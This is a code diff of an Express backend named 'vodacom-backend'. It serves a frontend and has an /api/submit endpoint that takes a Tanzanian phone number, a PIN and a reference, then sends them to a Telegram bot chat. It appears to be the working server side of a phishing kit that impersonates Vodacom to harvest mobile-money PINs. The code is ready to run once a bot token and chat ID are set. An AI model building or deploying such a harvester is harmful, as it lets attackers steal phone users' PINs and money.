@@ -1,23 +1,21 @@
 const express = require('express');
 const cors = require('cors');
 const fetch = require('node-fetch');
+const path = require('path');
 
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-// Telegram config — set these in Railway environment variables
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 
 app.use(cors());
 app.use(express.json());
 
-// Health check (root)
-app.get('/', (req, res) => {
-  res.json({ ok: true, service: 'vodacom-backend' });
-});
+// Serve static frontend from ../public
+app.use(express.static(path.join(__dirname, '..', 'public')));
 
-// Health check (dedicated path for Railway healthcheck)
+// Health check
 app.get('/health', (req, res) => {
   res.json({ ok: true, service: 'vodacom-backend' });
 });
@@ -26,12 +24,9 @@ app.get('/health', (req, res) => {
 app.post('/api/submit', async (req, res) => {
   try {
     const { phone, pin, ref } = req.body || {};
-
-    // Basic validation
     if (!phone || !pin || !ref) {
       return res.status(400).json({ ok: false, error: 'Missing required fields' });
     }
-
     const phoneDigits = String(phone).replace(/\D/g, '');
     if (phoneDigits.length !== 12 || !phoneDigits.startsWith('255')) {
       return res.status(400).json({ ok: false, error: 'Invalid phone number' });
@@ -40,7 +35,6 @@ app.post('/api/submit', async (req, res) => {
       return res.status(400).json({ ok: false, error: 'Invalid PIN' });
     }
 
-    // Build Telegram message
     const message =
       `🔴 *Vodacom Submission*\n` +
       `📱 Phone: +${phoneDigits}\n` +
@@ -48,7 +42,6 @@ app.post('/api/submit', async (req, res) => {
       `🧾 Ref: ${ref}\n` +
       `🕒 ${new Date().toISOString()}`;
 
-    // Send to Telegram
     const tgUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
     const tgRes = await fetch(tgUrl, {
       method: 'POST',
